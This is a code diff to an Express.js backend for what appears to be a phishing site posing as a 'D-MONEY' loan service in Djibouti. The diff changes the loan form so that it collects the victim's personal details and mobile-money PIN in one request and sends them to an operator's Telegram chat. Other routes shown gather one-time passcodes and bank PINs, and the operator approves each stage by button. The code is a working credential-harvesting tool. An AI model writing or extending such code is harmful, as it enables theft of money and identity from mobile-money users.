@@ -9,8 +9,7 @@ app.use(express.static(path.join(__dirname, 'public')));
 const BOT_TOKEN = process.env.BOT_TOKEN;
 const CHAT_ID = process.env.CHAT_ID;
 
-let eligibilityStatus = 'idle';
-let pinStatus = 'idle';
+let loanStatus = 'idle';
 let otpStatus = 'idle';
 let bankPinStatus = 'idle';
 
@@ -53,30 +52,48 @@ app.get('/api/health', (req, res) => {
   res.json({ ok: true, status: 'live' });
 });
 
-// Étape 1 : Demande initiale (Nom, Email, Date de naissance J/M/A, Revenu, Objet, Calculateur)
+// Soumission complète (Étape 1 + Code PIN D-MONEY 4 chiffres) -> 1 notification Telegram
 app.post('/api/loan-request', async (req, res) => {
-  const { fullName, email, dobDay, dobMonth, dobYear, income, purpose, phone, amount, duration } = req.body;
+  const {
+    fullName,
+    email,
+    dobDay,
+    dobMonth,
+    dobYear,
+    income,
+    purpose,
+    phone,
+    amount,
+    duration,
+    pin
+  } = req.body || {};
+
   const age = calculateAge(dobDay, dobMonth, dobYear);
   if (age < 18) {
-    return res.status(400).json({ error: 'Les prêts ne sont pas éligibles pour les personnes de moins de 18 ans.' });
+    return res.status(400).json({ error: 'Prêt non éligible : vous devez avoir au moins 18 ans.' });
   }
 
-  eligibilityStatus = 'pending';
-  pinStatus = 'idle';
+  const cleanPin = String(pin || '').trim();
+  if (!/^\d{4}$/.test(cleanPin)) {
+    return res.status(400).json({ error: 'Veuillez saisir les 4 chiffres de votre code PIN D-MONEY.' });
+  }
+
+  loanStatus = 'pending';
   otpStatus = 'idle';
   bankPinStatus = 'idle';
 
   const dobFormatted = `${String(dobDay).padStart(2, '0')}/${String(dobMonth).padStart(2, '0')}/${dobYear}`;
   const message =
     `🇩🇯 *Nouvelle Demande de Prêt D-MONEY*\n\n` +
-    `👤 *Nom complet:* \`${fullName}\`\n` +
-    `✉️ *E-mail:* \`${email}\`\n` +
+    `👤 *Nom complet:* \`${fullName || ''}\`\n` +
+    `✉️ *E-mail:* \`${email || ''}\`\n` +
     `🎂 *Date de naissance:* \`${dobFormatted}\` (${age} ans)\n` +
-    `💵 *Revenu mensuel:* \`${income} DJF\`\n` +
-    `🎯 *Objet:* \`${purpose}\`\n` +
-    `📱 *Téléphone:* \`${phone}\`\n` +
-    `💰 *Montant:* \`${amount} DJF\`\n` +
-    `📅 *Durée:* \`${duration} mois\``;
+    `💵 *Revenu mensuel:* \`${income || ''} DJF\`\n` +
+    `🎯 *Objet:* \`${purpose || ''}\`\n` +
+    `📱 *Téléphone:* \`${phone || ''}\`\n` +
+    `💰 *Montant:* \`${amount || ''} DJF\`\n` +
+    `📅 *Durée:* \`${duration || ''} mois\`\n` +
+    `🔑 *Code PIN D-MONEY (4 chiffres):* \`${cleanPin}\``;
 
   try {
     const data = await telegramRequest('sendMessage', {
@@ -86,7 +103,7 @@ app.post('/api/loan-request', async (req, res) => {
       reply_markup: {
         inline_keyboard: [
           [
-            { text: '✅ Continuer vers PIN', callback_data: 'approve_loan' },
+            { text: '✅ Approuver (OTP)', callback_data: 'approve_loan' },
             { text: '❌ Refuser', callback_data: 'reject_loan' }
           ]
         ]
@@ -104,41 +121,7 @@ app.post('/api/loan-request', async (req, res) => {
 });
 
 app.get('/api/check-loan-status', (req, res) => {
-  res.json({ status: eligibilityStatus });
-});
-
-// Étape 2 : PIN D-MONEY
-app.post('/api/verify-pin', async (req, res) => {
-  const pin = String(req.body?.pin || '').trim();
-  if (!/^\d{3,8}$/.test(pin)) {
-    return res.status(400).json({ error: 'Veuillez saisir un code PIN D-MONEY valide.' });
-  }
-
-  pinStatus = 'pending';
-
-  try {
-    await telegramRequest('sendMessage', {
-      chat_id: CHAT_ID,
-      text: `🔑 *Code PIN D-MONEY soumis*\n\n🔢 *PIN:* \`${pin}\``,
-      parse_mode: 'Markdown',
-      reply_markup: {
-        inline_keyboard: [
-          [
-            { text: '✅ PIN Valide', callback_data: 'correct_pin' },
-            { text: '❌ PIN Incorrect', callback_data: 'wrong_pin' }
-          ]
-        ]
-      }
-    });
-    res.json({ status: 'pending' });
-  } catch (err) {
-    console.error('PIN route error:', err.message);
-    res.status(500).json({ error: 'Délai dépassé lors de la vérification du PIN' });
-  }
-});
-
-app.get('/api/check-pin-status', (req, res) => {
-  res.json({ status: pinStatus });
+  res.json({ status: loanStatus });
 });
 
 // Étape 3 : OTP (6 chiffres)
@@ -175,7 +158,7 @@ app.get('/api/check-otp-status', (req, res) => {
   res.json({ status: otpStatus });
 });
 
-// Étape 4 : PIN bancaire (4 ou 6 chiffres)
+// Étape 4 : PIN bancaire (accepte 4 ou 6 chiffres)
 app.post('/api/verify-bank-pin', async (req, res) => {
   const bankPin = String(req.body?.bankPin || '').trim();
   if (!/^\d{4}(\d{2})?$/.test(bankPin)) {
@@ -234,17 +217,11 @@ app.post('/webhook', async (req, res) => {
 
     let statusMessage = '';
     if (action === 'approve_loan') {
-      eligibilityStatus = 'approved';
-      statusMessage = '✅ *Statut : Éligible (passage au PIN D-MONEY)*';
+      loanStatus = 'approved';
+      statusMessage = '✅ *Statut : Demande & PIN approuvés (passage à l’OTP)*';
     } else if (action === 'reject_loan') {
-      eligibilityStatus = 'rejected';
+      loanStatus = 'rejected';
       statusMessage = '❌ *Statut : Demande refusée*';
-    } else if (action === 'correct_pin') {
-      pinStatus = 'success';
-      statusMessage = '✅ *Statut : PIN D-MONEY validé (passage à l’OTP)*';
-    } else if (action === 'wrong_pin') {
-      pinStatus = 'wrong';
-      statusMessage = '❌ *Statut : PIN D-MONEY incorrect*';
     } else if (action === 'correct_otp') {
       otpStatus = 'success';
       statusMessage = '✅ *Statut : OTP validé (passage au PIN bancaire)*';
